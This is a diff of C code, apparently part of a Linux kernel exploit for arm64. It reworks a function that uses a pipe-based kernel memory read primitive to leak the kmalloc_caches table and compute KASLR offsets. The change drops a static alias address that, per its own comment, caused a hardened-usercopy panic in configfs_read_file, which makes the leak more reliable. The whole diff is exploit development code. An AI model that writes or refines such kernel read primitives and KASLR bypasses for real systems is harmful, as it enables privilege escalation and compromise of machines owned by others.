@@ -1111,14 +1111,11 @@ int pipe_reclaim_cache_gate(int fd) {
   uint64_t cache_slots[KMALLOC_CACHE_SLOTS];
   uint64_t canonical_slots[KMALLOC_CACHE_SLOTS];
   uint64_t runtime_alias_slots[KMALLOC_CACHE_SLOTS];
-  uint64_t alias_first = 0;
-  uint64_t canonical_first = 0;
   int64_t physvirt_offset_value = 0;
   uint64_t kimage_voffset_value = 0;
   memset(cache_slots, 0, sizeof(cache_slots));
   memset(canonical_slots, 0, sizeof(canonical_slots));
   memset(runtime_alias_slots, 0, sizeof(runtime_alias_slots));
-  uintptr_t kmalloc_caches = data_addr(KMALLOC_CACHES);
   uintptr_t kmalloc_caches_canonical = kaslr_image_addr(KMALLOC_CACHES);
   uintptr_t physvirt_offset_canonical =
       kaslr_image_addr(PHYSVIRT_OFFSET_IMAGE);
@@ -1152,20 +1149,6 @@ int pipe_reclaim_cache_gate(int fd) {
   }
   int runtime_alias_matches_canonical = 0;
   errno = 0;
-  ssize_t alias_word_ret =
-      pipe_cache_gate_read(fd, kmalloc_caches, &alias_first,
-                           sizeof(alias_first), "alias-word");
-  int alias_word_errno = errno;
-  errno = 0;
-  ssize_t canonical_word_ret = pipe_cache_gate_read(
-      fd, kmalloc_caches_canonical, &canonical_first, sizeof(canonical_first),
-      "canonical-word");
-  int canonical_word_errno = errno;
-  errno = 0;
-  ssize_t alias_table_ret = pipe_cache_gate_read(
-      fd, kmalloc_caches, cache_slots, sizeof(cache_slots), "alias-table");
-  int alias_table_errno = errno;
-  errno = 0;
   ssize_t canonical_table_ret = pipe_cache_gate_read(
       fd, kmalloc_caches_canonical, canonical_slots, sizeof(canonical_slots),
       "canonical-table");
@@ -1176,10 +1159,11 @@ int pipe_reclaim_cache_gate(int fd) {
       canonical_table_ret == (ssize_t)sizeof(canonical_slots) &&
       memcmp(runtime_alias_slots, canonical_slots,
              sizeof(runtime_alias_slots)) == 0;
-  /* data_addr() still uses the profile's static physical load address. On
-   * this firmware it points at a different mapping for kmalloc_caches. Only
-   * let the cache gate consume the runtime-derived alias after a complete
-   * byte-for-byte check against the canonical image mapping. */
+  /* Do not probe data_addr(KMALLOC_CACHES): on this firmware that static
+   * alias resolves into an unrelated SLUB object and hardened usercopy
+   * panics when configfs_read_file copies from it. Use only the runtime
+   * direct-map address, and consume it only after a complete comparison
+   * against the canonical image mapping. */
   int cache_table_valid = runtime_alias_matches_canonical;
   if (cache_table_valid) {
     memcpy(cache_slots, runtime_alias_slots, sizeof(cache_slots));
@@ -1202,16 +1186,13 @@ int pipe_reclaim_cache_gate(int fd) {
           runtime_alias_table_errno, runtime_alias_matches_canonical,
           (unsigned long long)runtime_alias_slots[0],
           (unsigned long long)runtime_alias_slots[10]);
-  pr_info("pipe cache table alias=%016zx canonical=%016zx bytes=%zu "
-          "word=%zd/%d:%016llx,%zd/%d:%016llx "
-          "table=%zd/%d,%zd/%d q0=%016llx,%016llx q10=%016llx,%016llx\n",
-          kmalloc_caches, kmalloc_caches_canonical, sizeof(cache_slots),
-          alias_word_ret, alias_word_errno,
-          (unsigned long long)alias_first,
-          canonical_word_ret, canonical_word_errno,
-          (unsigned long long)canonical_first,
-          alias_table_ret, alias_table_errno,
-          canonical_table_ret, canonical_table_errno,
+  pr_info("pipe cache table runtime_alias=%016zx canonical=%016zx bytes=%zu "
+          "table=%zd/%d,%zd/%d match=%d q0=%016llx,%016llx "
+          "q10=%016llx,%016llx\n",
+          kmalloc_caches_runtime_alias, kmalloc_caches_canonical,
+          sizeof(cache_slots), runtime_alias_table_ret,
+          runtime_alias_table_errno, canonical_table_ret,
+          canonical_table_errno, runtime_alias_matches_canonical,
           (unsigned long long)cache_slots[0],
           (unsigned long long)canonical_slots[0],
           (unsigned long long)cache_slots[10],
